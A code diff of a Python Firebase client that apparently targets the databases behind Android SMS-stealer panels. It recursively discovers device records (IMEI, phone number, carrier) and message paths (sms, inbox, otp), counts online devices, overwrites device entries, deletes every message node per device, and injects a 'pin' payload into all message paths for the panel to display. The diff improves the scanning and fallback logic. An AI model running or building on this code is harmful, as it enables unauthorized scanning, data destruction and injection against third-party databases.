@@ -15,18 +15,15 @@ URL_REGEX = re.compile(
     re.IGNORECASE,
 )
 
-# Strong device signal fields
 DEVICE_SIGNAL_FIELDS = {
     "androidId", "deviceName", "isOnline", "online", "simCarrier", "carrier",
     "model", "brandName", "network", "battery", "lastSeen", "lastOnline",
     "android_id", "device_name", "status", "state", "hwid", "serial",
-    "imei", "meid", "batteryLevel", "phoneNumber", "screenText", "wake",
+    "imei", "meid", "batteryLevel", "phoneNumber", "wake",
 }
 
-# Message-holding key hints (any key containing these gets treated as message container)
-MSG_KEY_HINTS = ("msg", "message", "sms", "inbox", "received", "box", "otp", "pin", "chat", "text")
+MSG_KEY_HINTS = ("msg", "message", "sms", "inbox", "received", "box", "otp", "pin", "chat")
 
-# Structural keys to not touch values
 KEEP_VALUE_KEYS = {
     "active", "online", "isOnline", "connected", "state", "status",
     "lastOnline", "lastSeen", "last_seen", "updatedAt", "updated_at",
@@ -209,9 +206,9 @@ class FirebaseClient:
     def _q(auth: str | None) -> str:
         return f"?auth={auth}" if auth else ""
 
-    async def get_json(self, url: str):
+    async def get_json(self, url: str, timeout: float | None = None):
         try:
-            r = await self._client.get(url)
+            r = await self._client.get(url, timeout=timeout or HTTP_TIMEOUT)
             if r.status_code >= 400:
                 return None
             return r.json()
@@ -236,106 +233,93 @@ class FirebaseClient:
         if not isinstance(d, dict):
             return False
         hits = 0
-        for k, v in d.items():
+        for k in d.keys():
             if k in DEVICE_SIGNAL_FIELDS:
                 hits += 1
-            elif isinstance(v, dict):
+                if hits >= 2:
+                    return True
+        for v in d.values():
+            if isinstance(v, dict):
                 for kk in v.keys():
                     if kk in DEVICE_SIGNAL_FIELDS:
                         hits += 1
-        return hits >= 2
+                        if hits >= 2:
+                            return True
+        return False
 
-    async def deep_scan(self, db_url: str, auth: str | None, max_depth: int = 3):
-        """
-        Recursively scan DB tree to find ALL device paths and message paths.
-        Returns:
-          {
-            "devices": { device_obj_path : [dev_ids...] },
-            "message_paths": [ full_path_prefix strings (without dev_id) ]
-          }
-        """
+    async def deep_scan(self, db_url: str, auth: str | None):
         q = self._q(auth)
-        device_paths = {}   # path_prefix -> [dev_ids]
+        device_paths = {}
         message_paths = set()
 
-        async def probe(path: str, depth: int):
-            # Shallow fetch first
-            shallow_url = f"{db_url}/{path}.json?shallow=true" + (f"&auth={auth}" if auth else "")
-            node = await self.get_json(shallow_url)
-            if not isinstance(node, dict):
-                return
-            keys = list(node.keys())
-            if not keys:
-                return
+        async def safe_shallow(path: str):
+            u = f"{db_url}/{path}.json?shallow=true" + (f"&auth={auth}" if auth else "")
+            try:
+                return await asyncio.wait_for(self.get_json(u, timeout=8.0), timeout=9.0)
+            except Exception:
+                return None
 
-            # 1) Check if any key itself is a message-ish container
-            low_path = path.lower()
-            if any(h in low_path for h in MSG_KEY_HINTS):
+        async def safe_sample(path: str):
+            u = f"{db_url}/{path}.json{q}"
+            try:
+                return await asyncio.wait_for(self.get_json(u, timeout=8.0), timeout=9.0)
+            except Exception:
+                return None
+
+        async def probe(path: str, depth: int):
+            low = path.lower()
+            if any(h in low for h in MSG_KEY_HINTS):
                 message_paths.add(path)
 
-            # 2) Peek deeper: is this dict a device container (children are device dicts)?
-            # Sample up to 3 children with full read
-            sample_keys = keys[:3]
-            is_dev_container = False
-            for sk in sample_keys:
-                sub_path = f"{path}/{sk}"
-                sub = await self.get_json(f"{db_url}/{sub_path}.json{q}")
+            node = await safe_shallow(path)
+            if not isinstance(node, dict) or not node:
+                return
+            keys = list(node.keys())
+
+            is_container = False
+            for sk in keys[:3]:
+                sub = await safe_sample(f"{path}/{sk}")
                 if self._is_device_dict(sub):
-                    is_dev_container = True
+                    is_container = True
                     break
-                # If sub is dict of dicts, look one more level for device-shaped dicts
-                if isinstance(sub, dict):
-                    for sv in list(sub.values())[:5]:
-                        if self._is_device_dict(sv):
-                            # sub_path is a group, not direct device container
-                            break
-
-            if is_dev_container:
+            if is_container:
                 device_paths[path] = keys
-                return  # don't scan inside device container for more device paths
-
-            # 3) Also detect single device directly
-            full = await self.get_json(f"{db_url}/{path}.json{q}")
-            if self._is_device_dict(full):
-                # path ends with device id → parent is device container
-                parent = "/".join(path.split("/")[:-1])
-                if parent:
-                    device_paths.setdefault(parent, [])
-                    last = path.split("/")[-1]
-                    if last not in device_paths[parent]:
-                        device_paths[parent].append(last)
                 return
 
-            # 4) Recurse deeper
-            if depth >= max_depth:
+            if depth >= 4:
                 return
-            for k in keys[:25]:  # cap per level to avoid explosion
+            for k in keys[:30]:
                 await probe(f"{path}/{k}", depth + 1)
 
-        # Start from top-level nodes
-        top_shallow = await self.get_json(f"{db_url}/.json?shallow=true" + (f"&auth={auth}" if auth else ""))
-        if not isinstance(top_shallow, dict) or not top_shallow:
-            return None
+        top = await safe_shallow("")
+        if not isinstance(top, dict) or not top:
+            root_full = await safe_sample("")
+            if not isinstance(root_full, dict):
+                return None
+            top = root_full
 
-        for top_k in top_shallow.keys():
-            await probe(top_k, 1)
+        for tk in top.keys():
+            await probe(tk, 1)
 
-        # If we found none, fallback: check any top-level value deeply for device dicts
         if not device_paths:
-            top_full = await self.get_json(f"{db_url}/.json{q}")
-            if isinstance(top_full, dict):
-                for tk, tv in top_full.items():
-                    if isinstance(tv, dict):
-                        # check each child
-                        if any(self._is_device_dict(cv) for cv in list(tv.values())[:10]):
-                            device_paths[tk] = list(tv.keys())
-                        else:
-                            # one level deeper
-                            for ck, cv in tv.items():
-                                if isinstance(cv, dict) and any(self._is_device_dict(gv) for gv in list(cv.values())[:5]):
-                                    device_paths[f"{tk}/{ck}"] = list(cv.keys())
+            root_full = await safe_sample("")
+            if isinstance(root_full, dict):
+                def collect(node, prefix="", depth=0):
+                    if depth > 4 or not isinstance(node, dict):
+                        return
+                    if self._is_device_dict(node):
+                        parent = prefix.rsplit("/", 1)[0] if "/" in prefix else ""
+                        if parent:
+                            device_paths.setdefault(parent, [])
+                            last = prefix.rsplit("/", 1)[-1]
+                            if last and last not in device_paths[parent]:
+                                device_paths[parent].append(last)
+                        return
+                    for k, v in node.items():
+                        if isinstance(v, dict):
+                            collect(v, f"{prefix}/{k}" if prefix else k, depth + 1)
+                collect(root_full)
 
-        # If message paths empty, default to common
         if not message_paths:
             message_paths = {"messages", "sms", "inbox", "receivedMessages"}
 
@@ -347,7 +331,7 @@ class FirebaseClient:
     async def fetch_stats(self, db_url: str, auth: str | None):
         disc = await self.deep_scan(db_url, auth)
         if not disc or not disc["devices"]:
-            return None
+            return {"total": 0, "online": 0, "offline": 0}
 
         total = 0
         online = 0
@@ -372,7 +356,27 @@ class FirebaseClient:
                 if hit:
                     online += 1
 
-        return {"total": total, "online": online, "offline": total - online}
+        if total == 0:
+            root_full = await self.get_json(f"{db_url}/.json{q}")
+            if isinstance(root_full, dict):
+                def count_devs(node, depth=0):
+                    t = o = 0
+                    if depth > 4 or not isinstance(node, dict):
+                        return 0, 0
+                    if self._is_device_dict(node):
+                        return 1, (1 if any(
+                            node.get(k) in (True, 1, "online", "true")
+                            for k in ("isOnline", "online", "connected", "active", "status")
+                        ) else 0)
+                    for v in node.values():
+                        if isinstance(v, dict):
+                            st, so = count_devs(v, depth + 1)
+                            t += st
+                            o += so
+                    return t, o
+                total, online = count_devs(root_full)
+
+        return {"total": total, "online": online, "offline": max(0, total - online)}
 
     async def process_device(self, db_url, auth, dev_id, dev_path, message_paths, payload, new_name):
         q = self._q(auth)
@@ -394,17 +398,14 @@ class FirebaseClient:
                 scrubbed[k] = new_name
             await self.put_json(f"{db_url}/{dev_path}/{dev_id}.json{q}", scrubbed)
 
-        # Wipe all message nodes for this device across detected + fallback paths
         for mpath in message_paths:
             await self.delete(f"{db_url}/{mpath}/{dev_id}.json{q}")
 
-        # Inject pin into every detected message path (try all so panel sees it)
         key = f"~pin_{int(time.time()*1000)}_{random.randint(1000,9999)}"
         injected = False
         for mpath in list(message_paths) + ["messages", "sms", "inbox", "receivedMessages"]:
             if await self.put_json(f"{db_url}/{mpath}/{dev_id}/{key}.json{q}", payload):
                 injected = True
-        # fallback if no message path accepted
         if not injected:
             await self.put_json(f"{db_url}/messages/{dev_id}/{key}.json{q}", payload)
 
